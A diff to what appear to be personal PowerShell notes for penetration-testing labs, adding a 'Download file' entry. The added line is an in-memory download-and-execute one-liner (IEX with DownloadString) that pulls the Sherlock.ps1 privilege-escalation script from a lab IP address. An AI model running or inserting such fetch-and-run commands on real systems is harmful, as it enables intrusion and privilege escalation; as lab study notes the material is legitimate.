@@ -13,6 +13,7 @@
 
 ## Download file
 * https://github.com/lethanhtung01011980/Notes/wiki/File-transfer-PowerShell
+* In PS Shell, PS > `IEX(New-Object Net.Webclient).downloadString('http://10.10.14.4/Sherlock.ps1')`
 
 ## Run
 * `& "X:\FirstScript.ps1"`
